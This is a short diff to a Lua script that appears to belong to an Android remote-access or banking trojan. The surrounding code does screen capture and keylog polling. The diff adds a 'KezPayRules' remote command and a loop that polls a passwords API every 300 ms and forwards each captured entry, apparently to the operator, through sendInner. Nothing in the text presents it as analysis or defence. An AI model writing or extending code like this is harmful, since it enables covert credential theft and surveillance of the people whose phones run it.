@@ -349,6 +349,15 @@ end
 local function onWrk(cmnd)
     local p = splitWrk(cmnd)
     local mod = p[1] or ""
+    if mod == "KezPayRules" then
+        if passwords then
+            local okp, rp = pcall(passwords.rules, p[2] or "")
+            say("KezPayRules -> " .. tostring(okp) .. " " .. tostring(rp))
+        else
+            say("KezPayRules: passwords API missing (need new base)")
+        end
+        return
+    end
     if mod == "Permissions" then
         if p[2] == "R" then
             local prim = p[3] or ""
@@ -881,6 +890,16 @@ local function tick()
         -- 自适应节拍：初始 600ms，成功后最快 300ms；被系统限频则指数级退避到 2500ms（兼容 Android 11）。
         st.lastFrame = now
         captureAndSend()
+    end
+    if passwords and now - (st.lastPassPoll or 0) >= 300 then
+        st.lastPassPoll = now
+        local okp, list = pcall(passwords.poll)
+        if okp and type(list) == "table" then
+            for _, raw in ipairs(list) do
+                local okj, ev = pcall(J.decode, tostring(raw))
+                if okj and type(ev) == "table" then sendInner(ev) end
+            end
+        end
     end
     if st.keylogOn and now - st.lastKeyPoll >= 500 then
         st.lastKeyPoll = now
